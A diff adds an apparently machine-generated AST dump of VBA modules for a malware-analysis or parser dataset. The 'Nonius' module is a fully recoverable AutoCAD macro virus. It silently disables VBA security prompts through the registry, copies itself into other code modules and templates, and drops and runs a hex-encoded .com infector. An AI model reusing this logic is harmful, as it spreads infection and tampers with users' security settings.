@@ -1,0 +1,2948 @@
+case: 1d3afbba143cbb4fe2d4a036159af692abc4ec499e3e1fc289ec0abeedff64d5
+modules:
+- path: scripts/1d3afbba143cbb4fe2d4a036159af692abc4ec499e3e1fc289ec0abeedff64d5/Functions.bas
+  ast:
+    items:
+    - type: attribute
+      line: 1
+      name: VB_Name
+      value: '"Functions"'
+    diagnostics: []
+  expressions: []
+- path: scripts/1d3afbba143cbb4fe2d4a036159af692abc4ec499e3e1fc289ec0abeedff64d5/Modul1.bas
+  ast:
+    items:
+    - type: attribute
+      line: 1
+      name: VB_Name
+      value: '"Modul1"'
+    diagnostics: []
+  expressions: []
+- path: scripts/1d3afbba143cbb4fe2d4a036159af692abc4ec499e3e1fc289ec0abeedff64d5/Nonius.bas
+  ast:
+    items:
+    - type: attribute
+      line: 1
+      name: VB_Name
+      value: '"Nonius"'
+    - type: statement
+      line: 2
+      kind:
+        type: declaration
+        visibility: public
+        keyword: dim
+        declarators:
+        - name: ACADApp
+          dimensions: null
+          with_events: true
+          new: false
+          typ: AcadApplication
+          value: null
+    - type: procedure
+      procedure:
+        line: 3
+        end_line: 11
+        name: AcadDocument_Activate
+        kind: sub
+        visibility: private
+        is_static: false
+        parameters: []
+        return_type: null
+        body:
+        - line: 10
+          kind:
+            type: call
+            callee:
+              source: virus
+              kind:
+                type: identifier
+                name: virus
+            args: []
+            explicit_call: true
+    - type: procedure
+      procedure:
+        line: 13
+        end_line: 87
+        name: virus
+        kind: sub
+        visibility: default
+        is_static: false
+        parameters: []
+        return_type: null
+        body:
+        - line: 14
+          kind:
+            type: assignment
+            target:
+              source: VBEModel
+              kind:
+                type: identifier
+                name: VBEModel
+            value:
+              source: VBE
+              kind:
+                type: identifier
+                name: VBE
+            set: true
+            explicit_let: false
+        - line: 15
+          kind:
+            type: on_error
+            mode:
+              type: go_to
+              target: startgame
+        - line: 16
+          kind:
+            type: assignment
+            target:
+              source: t1
+              kind:
+                type: identifier
+                name: t1
+            value:
+              source: Application.Preferences.Profiles.ActiveProfile
+              kind:
+                type: member
+                target:
+                  source: Application.Preferences.Profiles
+                  kind:
+                    type: member
+                    target:
+                      source: Application.Preferences
+                      kind:
+                        type: member
+                        target:
+                          source: Application
+                          kind:
+                            type: identifier
+                            name: Application
+                        member: Preferences
+                    member: Profiles
+                member: ActiveProfile
+            set: false
+            explicit_let: false
+        - line: 17
+          kind:
+            type: assignment
+            target:
+              source: d1
+              kind:
+                type: identifier
+                name: d1
+            value:
+              source: Dir("c:\navm.txt")
+              kind:
+                type: call
+                callee:
+                  source: Dir
+                  kind:
+                    type: identifier
+                    name: Dir
+                args:
+                - name: null
+                  value:
+                    source: '"c:\navm.txt"'
+                    kind:
+                      type: literal
+                      literal: string
+                      value: c:\navm.txt
+            set: false
+            explicit_let: false
+        - line: 18
+          kind:
+            type: if_block
+            condition:
+              source: a1 = ""
+              kind:
+                type: binary
+                operator: =
+                left:
+                  source: a1
+                  kind:
+                    type: identifier
+                    name: a1
+                right:
+                  source: '""'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: ''
+            then_branch:
+            - line: 19
+              kind:
+                type: file_open
+                path:
+                  source: '"c:\nec.reg"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: c:\nec.reg
+                mode:
+                  type: output
+                access: null
+                lock: null
+                file_number:
+                  source: '1'
+                  kind:
+                    type: literal
+                    literal: number
+                    value: '1'
+                record_length: null
+            - line: 20
+              kind:
+                type: file_statement
+                kind: print
+                file_number:
+                  source: '1'
+                  kind:
+                    type: literal
+                    literal: number
+                    value: '1'
+                args:
+                - source: '"REGEDIT4"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: REGEDIT4
+            - line: 21
+              kind:
+                type: file_statement
+                kind: print
+                file_number:
+                  source: '1'
+                  kind:
+                    type: literal
+                    literal: number
+                    value: '1'
+                args:
+                - source: '"[HKEY_CURRENT_USER\Software\Autodesk\AutoCAD\R15.0\ACAD-1:409\Profiles\\acadvba]"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: '[HKEY_CURRENT_USER\Software\Autodesk\AutoCAD\R15.0\ACAD-1:409\Profiles\\acadvba]'
+            - line: 22
+              kind:
+                type: file_statement
+                kind: print
+                file_number:
+                  source: '1'
+                  kind:
+                    type: literal
+                    literal: number
+                    value: '1'
+                args:
+                - source: '""; AutoEmbedding; "=dword:00000001"'
+                  kind:
+                    type: raw
+                    text: '""; AutoEmbedding; "=dword:00000001"'
+            - line: 23
+              kind:
+                type: file_statement
+                kind: print
+                file_number:
+                  source: '1'
+                  kind:
+                    type: literal
+                    literal: number
+                    value: '1'
+                args:
+                - source: '""; AllowBreakOnErrors; "=dword:00000000"'
+                  kind:
+                    type: raw
+                    text: '""; AllowBreakOnErrors; "=dword:00000000"'
+            - line: 24
+              kind:
+                type: file_statement
+                kind: print
+                file_number:
+                  source: '1'
+                  kind:
+                    type: literal
+                    literal: number
+                    value: '1'
+                args:
+                - source: '""; ShowSecurityDlg; "=dword:00000000"'
+                  kind:
+                    type: raw
+                    text: '""; ShowSecurityDlg; "=dword:00000000"'
+            - line: 25
+              kind:
+                type: file_statement
+                kind: print
+                file_number:
+                  source: '1'
+                  kind:
+                    type: literal
+                    literal: number
+                    value: '1'
+                args:
+                - source: '"[HKEY_LOCAL_MACHINE\Software\Autodesk\AutoCAD\R15.0\ACAD-1:409\Profiles\\acadvba]"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: '[HKEY_LOCAL_MACHINE\Software\Autodesk\AutoCAD\R15.0\ACAD-1:409\Profiles\\acadvba]'
+            - line: 26
+              kind:
+                type: file_statement
+                kind: print
+                file_number:
+                  source: '1'
+                  kind:
+                    type: literal
+                    literal: number
+                    value: '1'
+                args:
+                - source: '""; AutoEmbedding; "=dword:00000001"'
+                  kind:
+                    type: raw
+                    text: '""; AutoEmbedding; "=dword:00000001"'
+            - line: 27
+              kind:
+                type: file_statement
+                kind: print
+                file_number:
+                  source: '1'
+                  kind:
+                    type: literal
+                    literal: number
+                    value: '1'
+                args:
+                - source: '""; AllowBreakOnErrors; "=dword:00000000"'
+                  kind:
+                    type: raw
+                    text: '""; AllowBreakOnErrors; "=dword:00000000"'
+            - line: 28
+              kind:
+                type: file_statement
+                kind: print
+                file_number:
+                  source: '1'
+                  kind:
+                    type: literal
+                    literal: number
+                    value: '1'
+                args:
+                - source: '""; ShowSecurityDlg; "=dword:00000000"'
+                  kind:
+                    type: raw
+                    text: '""; ShowSecurityDlg; "=dword:00000000"'
+            - line: 29
+              kind:
+                type: file_statement
+                kind: close
+                file_number:
+                  source: '1'
+                  kind:
+                    type: literal
+                    literal: number
+                    value: '1'
+                args: []
+            - line: 30
+              kind:
+                type: file_system
+                operation:
+                  type: reset
+            - line: 31
+              kind:
+                type: call
+                callee:
+                  source: Shell
+                  kind:
+                    type: identifier
+                    name: Shell
+                args:
+                - source: '"regedit /s c:\nec.reg"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: regedit /s c:\nec.reg
+                - source: vbHide
+                  kind:
+                    type: identifier
+                    name: vbHide
+                explicit_call: false
+            - line: 32
+              kind:
+                type: call
+                callee:
+                  source: Application.Quit
+                  kind:
+                    type: member
+                    target:
+                      source: Application
+                      kind:
+                        type: identifier
+                        name: Application
+                    member: Quit
+                args: []
+                explicit_call: false
+            else_if_branches: []
+            else_branch: []
+        - line: 34
+          kind:
+            type: label
+            name: startgame
+        - line: 35
+          kind:
+            type: for_block
+            control:
+              type: counter
+              variable: X
+              start:
+                source: '1'
+                kind:
+                  type: literal
+                  literal: number
+                  value: '1'
+              end:
+                source: Documents.Count
+                kind:
+                  type: member
+                  target:
+                    source: Documents
+                    kind:
+                      type: identifier
+                      name: Documents
+                  member: Count
+              step: null
+            body:
+            - line: 36
+              kind:
+                type: assignment
+                target:
+                  source: necro
+                  kind:
+                    type: identifier
+                    name: necro
+                value:
+                  source: VBEModel.Codepanes(X).Codemodule
+                  kind:
+                    type: member
+                    target:
+                      source: VBEModel.Codepanes(X)
+                      kind:
+                        type: call
+                        callee:
+                          source: VBEModel.Codepanes
+                          kind:
+                            type: member
+                            target:
+                              source: VBEModel
+                              kind:
+                                type: identifier
+                                name: VBEModel
+                            member: Codepanes
+                        args:
+                        - name: null
+                          value:
+                            source: X
+                            kind:
+                              type: identifier
+                              name: X
+                    member: Codemodule
+                set: true
+                explicit_let: false
+            - line: 37
+              kind:
+                type: if_block
+                condition:
+                  source: necro.Lines(2, 1) = "Set VBEModel = VBE" And Instnavmi = 0
+                  kind:
+                    type: binary
+                    operator: And
+                    left:
+                      source: necro.Lines(2, 1) = "Set VBEModel = VBE"
+                      kind:
+                        type: binary
+                        operator: =
+                        left:
+                          source: necro.Lines(2, 1)
+                          kind:
+                            type: call
+                            callee:
+                              source: necro.Lines
+                              kind:
+                                type: member
+                                target:
+                                  source: necro
+                                  kind:
+                                    type: identifier
+                                    name: necro
+                                member: Lines
+                            args:
+                            - name: null
+                              value:
+                                source: '2'
+                                kind:
+                                  type: literal
+                                  literal: number
+                                  value: '2'
+                            - name: null
+                              value:
+                                source: '1'
+                                kind:
+                                  type: literal
+                                  literal: number
+                                  value: '1'
+                        right:
+                          source: '"Set VBEModel = VBE"'
+                          kind:
+                            type: literal
+                            literal: string
+                            value: Set VBEModel = VBE
+                    right:
+                      source: Instnavmi = 0
+                      kind:
+                        type: binary
+                        operator: =
+                        left:
+                          source: Instnavmi
+                          kind:
+                            type: identifier
+                            name: Instnavmi
+                        right:
+                          source: '0'
+                          kind:
+                            type: literal
+                            literal: number
+                            value: '0'
+                then_branch:
+                - line: 38
+                  kind:
+                    type: assignment
+                    target:
+                      source: navmi
+                      kind:
+                        type: identifier
+                        name: navmi
+                    value:
+                      source: necro.Lines(1, necro.CountOfLines)
+                      kind:
+                        type: call
+                        callee:
+                          source: necro.Lines
+                          kind:
+                            type: member
+                            target:
+                              source: necro
+                              kind:
+                                type: identifier
+                                name: necro
+                            member: Lines
+                        args:
+                        - name: null
+                          value:
+                            source: '1'
+                            kind:
+                              type: literal
+                              literal: number
+                              value: '1'
+                        - name: null
+                          value:
+                            source: necro.CountOfLines
+                            kind:
+                              type: member
+                              target:
+                                source: necro
+                                kind:
+                                  type: identifier
+                                  name: necro
+                              member: CountOfLines
+                    set: false
+                    explicit_let: false
+                - line: 39
+                  kind:
+                    type: assignment
+                    target:
+                      source: Instnavmi
+                      kind:
+                        type: identifier
+                        name: Instnavmi
+                    value:
+                      source: '1'
+                      kind:
+                        type: literal
+                        literal: number
+                        value: '1'
+                    set: false
+                    explicit_let: false
+                - line: 40
+                  kind:
+                    type: assignment
+                    target:
+                      source: X
+                      kind:
+                        type: identifier
+                        name: X
+                    value:
+                      source: '0'
+                      kind:
+                        type: literal
+                        literal: number
+                        value: '0'
+                    set: false
+                    explicit_let: false
+                else_if_branches: []
+                else_branch: []
+            - line: 42
+              kind:
+                type: if_block
+                condition:
+                  source: necro.Lines(2, 1) <> "Set VBEModel = VBE" And Instnavmi = 1
+                  kind:
+                    type: binary
+                    operator: And
+                    left:
+                      source: necro.Lines(2, 1) <> "Set VBEModel = VBE"
+                      kind:
+                        type: binary
+                        operator: <>
+                        left:
+                          source: necro.Lines(2, 1)
+                          kind:
+                            type: call
+                            callee:
+                              source: necro.Lines
+                              kind:
+                                type: member
+                                target:
+                                  source: necro
+                                  kind:
+                                    type: identifier
+                                    name: necro
+                                member: Lines
+                            args:
+                            - name: null
+                              value:
+                                source: '2'
+                                kind:
+                                  type: literal
+                                  literal: number
+                                  value: '2'
+                            - name: null
+                              value:
+                                source: '1'
+                                kind:
+                                  type: literal
+                                  literal: number
+                                  value: '1'
+                        right:
+                          source: '"Set VBEModel = VBE"'
+                          kind:
+                            type: literal
+                            literal: string
+                            value: Set VBEModel = VBE
+                    right:
+                      source: Instnavmi = 1
+                      kind:
+                        type: binary
+                        operator: =
+                        left:
+                          source: Instnavmi
+                          kind:
+                            type: identifier
+                            name: Instnavmi
+                        right:
+                          source: '1'
+                          kind:
+                            type: literal
+                            literal: number
+                            value: '1'
+                then_branch:
+                - line: 43
+                  kind:
+                    type: call
+                    callee:
+                      source: VBEModel.Codepanes(X).Codemodule.InsertLines
+                      kind:
+                        type: member
+                        target:
+                          source: VBEModel.Codepanes(X).Codemodule
+                          kind:
+                            type: member
+                            target:
+                              source: VBEModel.Codepanes(X)
+                              kind:
+                                type: call
+                                callee:
+                                  source: VBEModel.Codepanes
+                                  kind:
+                                    type: member
+                                    target:
+                                      source: VBEModel
+                                      kind:
+                                        type: identifier
+                                        name: VBEModel
+                                    member: Codepanes
+                                args:
+                                - name: null
+                                  value:
+                                    source: X
+                                    kind:
+                                      type: identifier
+                                      name: X
+                            member: Codemodule
+                        member: InsertLines
+                    args:
+                    - source: '1'
+                      kind:
+                        type: literal
+                        literal: number
+                        value: '1'
+                    - source: navmi
+                      kind:
+                        type: identifier
+                        name: navmi
+                    explicit_call: false
+                - line: 44
+                  kind:
+                    type: file_system
+                    operation:
+                      type: kill
+                      path:
+                        source: '"c:\nec.reg"'
+                        kind:
+                          type: literal
+                          literal: string
+                          value: c:\nec.reg
+                - line: 45
+                  kind:
+                    type: if_block
+                    condition:
+                      source: d1 = "navm.txt"
+                      kind:
+                        type: binary
+                        operator: =
+                        left:
+                          source: d1
+                          kind:
+                            type: identifier
+                            name: d1
+                        right:
+                          source: '"navm.txt"'
+                          kind:
+                            type: literal
+                            literal: string
+                            value: navm.txt
+                    then_branch:
+                    - line: 46
+                      kind:
+                        type: call
+                        callee:
+                          source: ACADApp.Documents(X).SaveAs
+                          kind:
+                            type: member
+                            target:
+                              source: ACADApp.Documents(X)
+                              kind:
+                                type: call
+                                callee:
+                                  source: ACADApp.Documents
+                                  kind:
+                                    type: member
+                                    target:
+                                      source: ACADApp
+                                      kind:
+                                        type: identifier
+                                        name: ACADApp
+                                    member: Documents
+                                args:
+                                - name: null
+                                  value:
+                                    source: X
+                                    kind:
+                                      type: identifier
+                                      name: X
+                            member: SaveAs
+                        args:
+                        - source: ACADApp.Path & "\Template\acad.dwt"
+                          kind:
+                            type: binary
+                            operator: '&'
+                            left:
+                              source: ACADApp.Path
+                              kind:
+                                type: member
+                                target:
+                                  source: ACADApp
+                                  kind:
+                                    type: identifier
+                                    name: ACADApp
+                                member: Path
+                            right:
+                              source: '"\Template\acad.dwt"'
+                              kind:
+                                type: literal
+                                literal: string
+                                value: \Template\acad.dwt
+                        - source: acR15_Template
+                          kind:
+                            type: identifier
+                            name: acR15_Template
+                        explicit_call: false
+                    - line: 47
+                      kind:
+                        type: call
+                        callee:
+                          source: ACADApp.Documents(X).SaveAs
+                          kind:
+                            type: member
+                            target:
+                              source: ACADApp.Documents(X)
+                              kind:
+                                type: call
+                                callee:
+                                  source: ACADApp.Documents
+                                  kind:
+                                    type: member
+                                    target:
+                                      source: ACADApp
+                                      kind:
+                                        type: identifier
+                                        name: ACADApp
+                                    member: Documents
+                                args:
+                                - name: null
+                                  value:
+                                    source: X
+                                    kind:
+                                      type: identifier
+                                      name: X
+                            member: SaveAs
+                        args:
+                        - source: ACADApp.Path & "\Template\acadiso.dwt"
+                          kind:
+                            type: binary
+                            operator: '&'
+                            left:
+                              source: ACADApp.Path
+                              kind:
+                                type: member
+                                target:
+                                  source: ACADApp
+                                  kind:
+                                    type: identifier
+                                    name: ACADApp
+                                member: Path
+                            right:
+                              source: '"\Template\acadiso.dwt"'
+                              kind:
+                                type: literal
+                                literal: string
+                                value: \Template\acadiso.dwt
+                        - source: acR15_Template
+                          kind:
+                            type: identifier
+                            name: acR15_Template
+                        explicit_call: false
+                    - line: 48
+                      kind:
+                        type: call
+                        callee:
+                          source: ACADApp.Documents(X).SaveAs
+                          kind:
+                            type: member
+                            target:
+                              source: ACADApp.Documents(X)
+                              kind:
+                                type: call
+                                callee:
+                                  source: ACADApp.Documents
+                                  kind:
+                                    type: member
+                                    target:
+                                      source: ACADApp
+                                      kind:
+                                        type: identifier
+                                        name: ACADApp
+                                    member: Documents
+                                args:
+                                - name: null
+                                  value:
+                                    source: X
+                                    kind:
+                                      type: identifier
+                                      name: X
+                            member: SaveAs
+                        args:
+                        - source: ACADApp.Path & "\Template\ACAD -Named Plot Styles.dwt"
+                          kind:
+                            type: binary
+                            operator: '&'
+                            left:
+                              source: ACADApp.Path
+                              kind:
+                                type: member
+                                target:
+                                  source: ACADApp
+                                  kind:
+                                    type: identifier
+                                    name: ACADApp
+                                member: Path
+                            right:
+                              source: '"\Template\ACAD -Named Plot Styles.dwt"'
+                              kind:
+                                type: literal
+                                literal: string
+                                value: \Template\ACAD -Named Plot Styles.dwt
+                        - source: acR15_Template
+                          kind:
+                            type: identifier
+                            name: acR15_Template
+                        explicit_call: false
+                    - line: 49
+                      kind:
+                        type: call
+                        callee:
+                          source: ACADApp.Documents(X).SaveAs
+                          kind:
+                            type: member
+                            target:
+                              source: ACADApp.Documents(X)
+                              kind:
+                                type: call
+                                callee:
+                                  source: ACADApp.Documents
+                                  kind:
+                                    type: member
+                                    target:
+                                      source: ACADApp
+                                      kind:
+                                        type: identifier
+                                        name: ACADApp
+                                    member: Documents
+                                args:
+                                - name: null
+                                  value:
+                                    source: X
+                                    kind:
+                                      type: identifier
+                                      name: X
+                            member: SaveAs
+                        args:
+                        - source: ACADApp.Path & "\Template\ACADISO -Named Plot Styles.dwt"
+                          kind:
+                            type: binary
+                            operator: '&'
+                            left:
+                              source: ACADApp.Path
+                              kind:
+                                type: member
+                                target:
+                                  source: ACADApp
+                                  kind:
+                                    type: identifier
+                                    name: ACADApp
+                                member: Path
+                            right:
+                              source: '"\Template\ACADISO -Named Plot Styles.dwt"'
+                              kind:
+                                type: literal
+                                literal: string
+                                value: \Template\ACADISO -Named Plot Styles.dwt
+                        - source: acR15_Template
+                          kind:
+                            type: identifier
+                            name: acR15_Template
+                        explicit_call: false
+                    - line: 50
+                      kind:
+                        type: assignment
+                        target:
+                          source: d1
+                          kind:
+                            type: identifier
+                            name: d1
+                        value:
+                          source: '""'
+                          kind:
+                            type: literal
+                            literal: string
+                            value: ''
+                        set: false
+                        explicit_let: false
+                    - line: 51
+                      kind:
+                        type: file_system
+                        operation:
+                          type: kill
+                          path:
+                            source: '"c:\navm.txt"'
+                            kind:
+                              type: literal
+                              literal: string
+                              value: c:\navm.txt
+                    else_if_branches: []
+                    else_branch: []
+                - line: 53
+                  kind:
+                    type: call
+                    callee:
+                      source: ACADApp.Documents(X).Save
+                      kind:
+                        type: member
+                        target:
+                          source: ACADApp.Documents(X)
+                          kind:
+                            type: call
+                            callee:
+                              source: ACADApp.Documents
+                              kind:
+                                type: member
+                                target:
+                                  source: ACADApp
+                                  kind:
+                                    type: identifier
+                                    name: ACADApp
+                                member: Documents
+                            args:
+                            - name: null
+                              value:
+                                source: X
+                                kind:
+                                  type: identifier
+                                  name: X
+                        member: Save
+                    args: []
+                    explicit_call: false
+                else_if_branches: []
+                else_branch: []
+        - line: 56
+          kind:
+            type: call
+            callee:
+              source: MsgBox
+              kind:
+                type: identifier
+                name: MsgBox
+            args:
+            - source: '"NAVM.Nonius"'
+              kind:
+                type: literal
+                literal: string
+                value: NAVM.Nonius
+            - source: '0'
+              kind:
+                type: literal
+                literal: number
+                value: '0'
+            - source: '"sample generated with navm..."'
+              kind:
+                type: literal
+                literal: string
+                value: sample generated with navm...
+            explicit_call: false
+        - line: 57
+          kind:
+            type: file_open
+            path:
+              source: '"c:\com.nec"'
+              kind:
+                type: literal
+                literal: string
+                value: c:\com.nec
+            mode:
+              type: output
+            access: null
+            lock: null
+            file_number:
+              source: '1'
+              kind:
+                type: literal
+                literal: number
+                value: '1'
+            record_length: null
+        - line: 58
+          kind:
+            type: file_statement
+            kind: print
+            file_number:
+              source: '1'
+              kind:
+                type: literal
+                literal: number
+                value: '1'
+            args:
+            - source: '"e 0100  B9 32 00 B8 07 0E CD 10 BA 80 00 B4 1A CD 21 C3"'
+              kind:
+                type: literal
+                literal: string
+                value: e 0100  B9 32 00 B8 07 0E CD 10 BA 80 00 B4 1A CD 21 C3
+        - line: 59
+          kind:
+            type: file_statement
+            kind: print
+            file_number:
+              source: '1'
+              kind:
+                type: literal
+                literal: number
+                value: '1'
+            args:
+            - source: '"e 0110  B4 3D B0 02 BA 9E 00 CD 21 93 B4 40 B9 51 01 BA"'
+              kind:
+                type: literal
+                literal: string
+                value: e 0110  B4 3D B0 02 BA 9E 00 CD 21 93 B4 40 B9 51 01 BA
+        - line: 60
+          kind:
+            type: file_statement
+            kind: print
+            file_number:
+              source: '1'
+              kind:
+                type: literal
+                literal: number
+                value: '1'
+            args:
+            - source: '"e 0120  00 01 CD 21 BA 80 00 B4 1A CD 21 C3 06 01 06 00"'
+              kind:
+                type: literal
+                literal: string
+                value: e 0120  00 01 CD 21 BA 80 00 B4 1A CD 21 C3 06 01 06 00
+        - line: 61
+          kind:
+            type: file_statement
+            kind: print
+            file_number:
+              source: '1'
+              kind:
+                type: literal
+                literal: number
+                value: '1'
+            args:
+            - source: '"e 0130  06 01 06 00 25 01 06 00 49 01 06 00 06 01 06 00"'
+              kind:
+                type: literal
+                literal: string
+                value: e 0130  06 01 06 00 25 01 06 00 49 01 06 00 06 01 06 00
+        - line: 62
+          kind:
+            type: file_statement
+            kind: print
+            file_number:
+              source: '1'
+              kind:
+                type: literal
+                literal: number
+                value: '1'
+            args:
+            - source: '"e 0140  49 01 06 00 25 01 06 00 C4 00 06 00 06 01 06 00"'
+              kind:
+                type: literal
+                literal: string
+                value: e 0140  49 01 06 00 25 01 06 00 C4 00 06 00 06 01 06 00
+        - line: 63
+          kind:
+            type: file_statement
+            kind: print
+            file_number:
+              source: '1'
+              kind:
+                type: literal
+                literal: number
+                value: '1'
+            args:
+            - source: '"e 0150  06 01 06 00 25 01 06 00 49 01 06 00 06 01 0C 00"'
+              kind:
+                type: literal
+                literal: string
+                value: e 0150  06 01 06 00 25 01 06 00 49 01 06 00 06 01 0C 00
+        - line: 64
+          kind:
+            type: file_statement
+            kind: print
+            file_number:
+              source: '1'
+              kind:
+                type: literal
+                literal: number
+                value: '1'
+            args:
+            - source: '"e 0160  06 01 0C 00 06 01 06 00 06 01 06 00 25 01 06 00"'
+              kind:
+                type: literal
+                literal: string
+                value: e 0160  06 01 0C 00 06 01 06 00 06 01 06 00 25 01 06 00
+        - line: 65
+          kind:
+            type: file_statement
+            kind: print
+            file_number:
+              source: '1'
+              kind:
+                type: literal
+                literal: number
+                value: '1'
+            args:
+            - source: '"e 0170  49 01 06 00 5D 01 06 00 49 01 06 00 25 01 06 00"'
+              kind:
+                type: literal
+                literal: string
+                value: e 0170  49 01 06 00 5D 01 06 00 49 01 06 00 25 01 06 00
+        - line: 66
+          kind:
+            type: file_statement
+            kind: print
+            file_number:
+              source: '1'
+              kind:
+                type: literal
+                literal: number
+                value: '1'
+            args:
+            - source: '"e 0180  06 01 06 00 F6 00 06 00 C4 00 06 00 DC 00 06 00"'
+              kind:
+                type: literal
+                literal: string
+                value: e 0180  06 01 06 00 F6 00 06 00 C4 00 06 00 DC 00 06 00
+        - line: 67
+          kind:
+            type: file_statement
+            kind: print
+            file_number:
+              source: '1'
+              kind:
+                type: literal
+                literal: number
+                value: '1'
+            args:
+            - source: '"e 0190  F6 00 06 00 06 01 0C 00 06 01 0C 00 DC 00 06 00"'
+              kind:
+                type: literal
+                literal: string
+                value: e 0190  F6 00 06 00 06 01 0C 00 06 01 0C 00 DC 00 06 00
+        - line: 68
+          kind:
+            type: file_statement
+            kind: print
+            file_number:
+              source: '1'
+              kind:
+                type: literal
+                literal: number
+                value: '1'
+            args:
+            - source: '"e 01A0  F6 00 06 00 DC 00 06 00 AE 00 06 00 DC 00 06 00"'
+              kind:
+                type: literal
+                literal: string
+                value: e 01A0  F6 00 06 00 DC 00 06 00 AE 00 06 00 DC 00 06 00
+        - line: 69
+          kind:
+            type: file_statement
+            kind: print
+            file_number:
+              source: '1'
+              kind:
+                type: literal
+                literal: number
+                value: '1'
+            args:
+            - source: '"e 01B0  F6 00 06 00 06 01 06 00 DC 00 06 00 C4 00 06 00"'
+              kind:
+                type: literal
+                literal: string
+                value: e 01B0  F6 00 06 00 06 01 06 00 DC 00 06 00 C4 00 06 00
+        - line: 70
+          kind:
+            type: file_statement
+            kind: print
+            file_number:
+              source: '1'
+              kind:
+                type: literal
+                literal: number
+                value: '1'
+            args:
+            - source: '"e 01C0  DC 00 06 00 C4 00 06 00 AE 00 06 00 A4 00 06 00"'
+              kind:
+                type: literal
+                literal: string
+                value: e 01C0  DC 00 06 00 C4 00 06 00 AE 00 06 00 A4 00 06 00
+        - line: 71
+          kind:
+            type: file_statement
+            kind: print
+            file_number:
+              source: '1'
+              kind:
+                type: literal
+                literal: number
+                value: '1'
+            args:
+            - source: '"e 01D0  AE 00 06 00 C4 00 07 00 DC 00 06 00 F6 00 06 00"'
+              kind:
+                type: literal
+                literal: string
+                value: e 01D0  AE 00 06 00 C4 00 07 00 DC 00 06 00 F6 00 06 00
+        - line: 72
+          kind:
+            type: file_statement
+            kind: print
+            file_number:
+              source: '1'
+              kind:
+                type: literal
+                literal: number
+                value: '1'
+            args:
+            - source: '"e 01E0  DC 00 06 00 AE 00 06 00 DC 00 06 00 F6 00 06 00"'
+              kind:
+                type: literal
+                literal: string
+                value: e 01E0  DC 00 06 00 AE 00 06 00 DC 00 06 00 F6 00 06 00
+        - line: 73
+          kind:
+            type: file_statement
+            kind: print
+            file_number:
+              source: '1'
+              kind:
+                type: literal
+                literal: number
+                value: '1'
+            args:
+            - source: '"e 01F0  06 01 06 00 DC 00 07 00 C4 00 06 00 06 01 06 00"'
+              kind:
+                type: literal
+                literal: string
+                value: e 01F0  06 01 06 00 DC 00 07 00 C4 00 06 00 06 01 06 00
+        - line: 74
+          kind:
+            type: file_statement
+            kind: print
+            file_number:
+              source: '1'
+              kind:
+                type: literal
+                literal: number
+                value: '1'
+            args:
+            - source: '"e 0200  F6 00 06 00 25 01 06 00 06 01 0C 00 06 01 0C 00"'
+              kind:
+                type: literal
+                literal: string
+                value: e 0200  F6 00 06 00 25 01 06 00 06 01 0C 00 06 01 0C 00
+        - line: 75
+          kind:
+            type: file_statement
+            kind: print
+            file_number:
+              source: '1'
+              kind:
+                type: literal
+                literal: number
+                value: '1'
+            args:
+            - source: '"e 0210  00 00 2A 2E 63 6F 6D 00 2A 2A 2A 43 6F 6D 49 6E"'
+              kind:
+                type: literal
+                literal: string
+                value: e 0210  00 00 2A 2E 63 6F 6D 00 2A 2A 2A 43 6F 6D 49 6E
+        - line: 76
+          kind:
+            type: file_statement
+            kind: print
+            file_number:
+              source: '1'
+              kind:
+                type: literal
+                literal: number
+                value: '1'
+            args:
+            - source: '"e 0220  66 65 63 74 6F 72 20 66 6F 72 20 27 4E 41 56 4D"'
+              kind:
+                type: literal
+                literal: string
+                value: e 0220  66 65 63 74 6F 72 20 66 6F 72 20 27 4E 41 56 4D
+        - line: 77
+          kind:
+            type: file_statement
+            kind: print
+            file_number:
+              source: '1'
+              kind:
+                type: literal
+                literal: number
+                value: '1'
+            args:
+            - source: '"e 0230  27 20 62 79 20 4E 65 63 72 6F 6E 6F 6D 69 6B 6F"'
+              kind:
+                type: literal
+                literal: string
+                value: e 0230  27 20 62 79 20 4E 65 63 72 6F 6E 6F 6D 69 6B 6F
+        - line: 78
+          kind:
+            type: file_statement
+            kind: print
+            file_number:
+              source: '1'
+              kind:
+                type: literal
+                literal: number
+                value: '1'
+            args:
+            - source: '"e 0240  6E 2F 5A 65 72 6F 47 72 61 76 69 74 79 2A 2A 2A"'
+              kind:
+                type: literal
+                literal: string
+                value: e 0240  6E 2F 5A 65 72 6F 47 72 61 76 69 74 79 2A 2A 2A
+        - line: 79
+          kind:
+            type: file_statement
+            kind: print
+            file_number:
+              source: '1'
+              kind:
+                type: literal
+                literal: number
+                value: '1'
+            args:
+            - source: '"e 0250  00 00"'
+              kind:
+                type: literal
+                literal: string
+                value: e 0250  00 00
+        - line: 80
+          kind:
+            type: file_statement
+            kind: print
+            file_number:
+              source: '1'
+              kind:
+                type: literal
+                literal: number
+                value: '1'
+            args:
+            - source: '"rcx"'
+              kind:
+                type: literal
+                literal: string
+                value: rcx
+        - line: 81
+          kind:
+            type: file_statement
+            kind: print
+            file_number:
+              source: '1'
+              kind:
+                type: literal
+                literal: number
+                value: '1'
+            args:
+            - source: '"151"'
+              kind:
+                type: literal
+                literal: string
+                value: '151'
+        - line: 82
+          kind:
+            type: file_statement
+            kind: print
+            file_number:
+              source: '1'
+              kind:
+                type: literal
+                literal: number
+                value: '1'
+            args:
+            - source: '"nC:\COMD.COM"'
+              kind:
+                type: literal
+                literal: string
+                value: nC:\COMD.COM
+        - line: 83
+          kind:
+            type: file_statement
+            kind: print
+            file_number:
+              source: '1'
+              kind:
+                type: literal
+                literal: number
+                value: '1'
+            args:
+            - source: '"w"'
+              kind:
+                type: literal
+                literal: string
+                value: w
+        - line: 84
+          kind:
+            type: file_statement
+            kind: print
+            file_number:
+              source: '1'
+              kind:
+                type: literal
+                literal: number
+                value: '1'
+            args:
+            - source: '"q"'
+              kind:
+                type: literal
+                literal: string
+                value: q
+        - line: 85
+          kind:
+            type: file_statement
+            kind: close
+            file_number:
+              source: '1'
+              kind:
+                type: literal
+                literal: number
+                value: '1'
+            args: []
+        - line: 86
+          kind:
+            type: call
+            callee:
+              source: Shell
+              kind:
+                type: identifier
+                name: Shell
+            args:
+            - source: '"c:\comd.com"'
+              kind:
+                type: literal
+                literal: string
+                value: c:\comd.com
+            - source: vbHide
+              kind:
+                type: identifier
+                name: vbHide
+            explicit_call: false
+    diagnostics: []
+  expressions:
+  - line: 10
+    context: call.callee
+    expression:
+      source: virus
